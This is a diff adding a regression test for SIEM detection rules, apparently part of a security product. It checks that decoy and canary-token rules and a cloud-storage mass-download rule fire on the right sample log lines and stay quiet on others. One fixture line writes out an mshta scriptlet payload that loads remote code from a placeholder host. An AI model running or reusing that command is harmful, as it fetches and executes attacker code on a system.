@@ -22616,6 +22616,148 @@ function goCaseWords(src: string, probe: string): string[] {
   }
 }
 
+// ── 901. Four rules for one decoy, and the object that never reached a field ──
+//
+// The deception cluster: `Honey File Accessed` (pack03), `Honeyfile Access
+// Detected` (pack11), `Canary File Accessed - Data Exfiltration Alert` (pack07)
+// and `Honeynet Traffic - Internal Attacker Detected` (pack11) all claimed the
+// same event as `Honeypot / Canary Token Triggered`. Twenty-two branches between
+// them, ONE of which was live. And the survivor was itself dark on the appliance
+// a small business actually buys.
+{
+  const compile901 = (file: string, name: string) => {
+    const src = read(file).replace(/^[ \t]*\/\/[^\n]*$/gm, "");
+    const at = src.indexOf(`name: "${name}"`);
+    ok(at >= 0, `901: the rule "${name}" is in the library`);
+    const blk = src.slice(at, src.indexOf("ruleLogic", at));
+    const pos: RegExp[] = [], neg: RegExp[] = [];
+    for (const m of blk.matchAll(/operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
+      const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
+      ok(cleaned.length <= 500, `901: "${name}" stays inside the 500-char cap  [${cleaned.length}]`);
+      (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
+    }
+    return { pos, neg, fires: (l: string) => pos.length > 0 && pos.every((r) => r.test(l)) && !neg.some((r) => r.test(l)) };
+  };
+  const hp = compile901("server/rules/pack03-powershell-advanced-attacks.ts", "Honeypot / Canary Token Triggered");
+  const dn = compile901("server/rules/pack11-cryptocurrency-blockchain-security.ts", "DNS Canary Token Resolution");
+  const cs = compile901("server/rules/pack05-saas-cloud-application-security.ts", "Cloud Storage Mass File Download");
+
+  const CANARY_TOKEN = 'Canarytoken triggered: token name "AWS creds in backup share", source 203.0.113.7';
+  for (const [line, want, why] of [
+    ["canary: [Canary] Incident: Shared File Opened, Canary: fileserver-canary (10.0.0.50), Attacker: 10.0.0.55", true,
+      "a Thinkst Canary appliance reporting the decoy file share was opened — measured MISS across the whole library"],
+    ["canary: [Canary] Incident: SMB File Open, Canary: fileserver-canary (10.0.0.50), Attacker: 10.0.0.55", true,
+      "…and the same appliance on an SMB open, whose incident name says nothing about canaries"],
+    [CANARY_TOKEN, true, "a canarytoken firing"],
+    ["[Decoy Engagement] attacker=10.0.0.55 decoy=FILESRV-DECOY sev=high", true,
+      "a deception platform reporting engagement with a decoy"],
+    ["[Lateral Movement] attacker=10.0.0.55 decoy=FILESRV-DECOY sev=high", true,
+      "…and one whose alert TYPE says nothing about decoys, so the decoy field is the evidence"],
+    ['[EventID 4663] Attempt to access an object by=jdoe object="C:\\Finance\\aaaa_passwords.xlsx" accessMask=0x1', true,
+      "the decoy FILENAME folded in from `Honey File Accessed` — the one live branch of the four withdrawn rules"],
+    ['[EventID 4663] Attempt to access an object by=jdoe object="C:\\Finance\\zzzz_apikeys.txt" accessMask=0x1', true,
+      "…and its pair, named to sort to the other end of a directory listing"],
+    ["honeypot1 cowrie: login attempt [root/123456] from 10.0.0.55 succeeded", true, "a honeypot recording a login"],
+    // THE OTHER MEANING OF THE WORD, and the reason these three are asserted
+    // rather than a negation being written. A canary DEPLOYMENT is progressive
+    // delivery and runs all day; this rule is CRITICAL. A guard was drafted and
+    // dropped because no branch here can match these lines — which is a claim
+    // that has to be checked, not assumed, and this is where it is checked.
+    ["rollouts-controller: Rollout finance-api step 2/4 setWeight canary weight 25% healthy", false,
+      "an Argo Rollouts canary step — progressive delivery, not deception"],
+    ["flagger: canary deployment finance-api promoted to primary after successful analysis", false,
+      "…and a Flagger canary deployment being promoted"],
+    ["SharePoint: FileAccessed by jdoe@contoso.com object=canary-release-plan.docx", false,
+      "…and a document about canary releases being opened"],
+    ["deployed new honeypot sensor to 10.0.0.50", false, "a honeypot being DEPLOYED, which is the defender's own work"],
+  ] as Array<[string, boolean, string]>) {
+    ok(hp.fires(line) === want, `901: the deception rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+
+  // The four withdrawn rules are gone from the packs AND declared retired, or
+  // their rows orphan themselves in every tenant database that already has them.
+  {
+    const retired = read("server/outOfBoxRules.ts");
+    const rules = readRuleSource();
+    for (const name of ["Honey File Accessed", "Honeyfile Access Detected",
+                        "Canary File Accessed - Data Exfiltration Alert",
+                        "Honeynet Traffic - Internal Attacker Detected"]) {
+      ok(!rules.includes(`name: "${name}"`), `901: "${name}" is withdrawn from the rule packs`);
+      ok(new RegExp(`"${name.replace(/[.*+?^${}()|[\]\\]/g, "\\$&")}":\\s*null`).test(retired),
+        `901: …and declared in RETIRED_RULE_NAMES, so the row is deleted rather than orphaned`);
+    }
+  }
+
+  // The DNS rule fired on the same canarytoken line as the survivor — two
+  // alerts for one event, one of them named for a resolution that never
+  // happened.
+  ok(dn.fires("named[123]: query: a1b2c3.canarytokens.com IN A from 10.0.0.55"),
+    "901: the DNS canary rule still fires on the token DOMAIN being resolved, which is its whole point");
+  ok(!dn.fires(CANARY_TOKEN),
+    "901: …and no longer on a token firing by some other channel, which the deception rule owns");
+  ok(hp.fires(CANARY_TOKEN),
+    "901: …so that event still raises exactly one alert rather than none");
+
+  for (const [line, want, why] of [
+    ["GetObject by jdoe service=s3.amazonaws.com resource=contoso-finance/exports/customers.csv bucket=contoso-finance objectKey=exports/customers.csv", true,
+      "an S3 object read as the CloudTrail composer renders it — operation FIRST, which a service-then-operation pattern misses"],
+    ['{"eventSource": "s3.amazonaws.com", "eventName": "GetObject", "requestParameters": {"key": "exports/customers.csv"}}', true,
+      "…and the raw record, where the service comes first"],
+    ["Azure Blob GetBlob container=backups blob=db.bak src=203.0.113.7", true, "an Azure blob read"],
+    ['{"protoPayload": {"methodName": "storage.objects.get", "resourceName": "projects/_/buckets/b/objects/o"}}', true,
+      "a Google Cloud Storage object read"],
+    ["shared_content_download: user=jdoe@contoso.com", true, "a Dropbox shared-content download"],
+    ["PutObject by jdoe service=s3.amazonaws.com bucket=contoso-finance objectKey=upload.csv", false,
+      "an object being WRITTEN, which is not a download"],
+    // THE OTHER S3 COMPOSER'S SHAPE, and it is here because a mutation that
+    // widened `AWS S3 GetObject` to `AWS S3 (Get|Put)Object` left the suite
+    // green: every write asserted above was the CloudTrail form, so the branch
+    // written for parseAWSS3Json's output had no negative case at all.
+    ["AWS S3 PutObject bucket=contoso-backups key=nightly/db-1.dump src=10.0.0.9", false,
+      "…and the same write as the S3-specific parser renders it"],
+    ["Azure Blob PutBlob container=backups blob=db.bak src=10.0.0.9", false, "…and the Azure write"],
+    ["mshta javascript:a=GetObject('script:http://evil.example/x.sct')", false,
+      "a scriptlet payload — `GetObject` here is a COM call, and a bare token for it fed another rule's counter until it was removed"],
+    ["ListObjects by jdoe service=s3.amazonaws.com bucket=contoso-finance", false, "listing a bucket, which reads no object"],
+  ] as Array<[string, boolean, string]>) {
+    ok(cs.fires(line) === want, `901: the mass-download rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+
+  // The M365 and Drive download events are LEFT to the rule that already counts
+  // them; this rule owns the object-storage APIs, which never say "download".
+  ok(readRuleSource().includes('name: "High Volume File Download Before Resignation"'),
+    "901: …and the rule that owns the M365 / Drive download events is still there to own them");
+
+  // The parser side. Matching the condition and COUNTING are different
+  // questions: the object identity reached the message and no field, so
+  // `uniqueField: "object_key"` resolved to "" on every S3 data event and the
+  // rule counted zero forever. tests/mass-download-counts-distinct-objects.test.ts
+  // drives the real fire path; these pin the composers that feed it.
+  {
+    const ct = read("server/parsers/pack01-cef.ts");
+    ok(/objectKey: obj\.requestParameters\.key\.slice/.test(ct),
+      "901: the CloudTrail composer puts the S3 object key in `fields`, which is what becomes `file.path`");
+    const s3 = read("server/parsers/pack12-batch-80-json-parsers.ts");
+    // Guarded, not merely absent: the clause must still print when there IS an
+    // error, which is the failure mode of every fix in this family.
+    ok(/errorCode \? `error=\$\{errorCode\}` : ""/.test(s3),
+      "901: …and the S3 parser's `error=` clause is conditional, so a SUCCESSFUL read no longer ends with an empty one");
+    ok(/objectKey: String\(key\)\.slice/.test(s3),
+      "901: …and that parser carries the object key into `fields` too, since a record can reach either S3 composer");
+    ok(/uriParts\?\.\[1\]/.test(s3) && /blobName: blobPath/.test(s3),
+      "901: …and the Azure Blob parser reads the container and blob out of the request URI, which is where Azure puts them");
+    const dec = read("server/parsers/pack17-batch-15-json-parsers.ts");
+    ok(/obj\.victim_ip \? `victim=/.test(dec) && /decoy=\$\{String\(obj\.decoy/.test(dec),
+      "901: …and the deception parser names the decoy instead of printing an empty `victim=`");
+  }
+
+  {
+    const m = /const BASELINE = (\d+);/.exec(read("tests/prose-chain-ratchet.test.ts"));
+    ok(m !== null && Number(m[1]) <= 342,
+      `901: the prose-chain baseline came down with this batch  [${m?.[1] ?? "absent"}]`);
+  }
+}
+
 console.log("\n═══════════════════════════════════════════════════");
 console.log(`  Security regression gate: ${passed} passed, ${failed} failed`);
 console.log("═══════════════════════════════════════════════════");
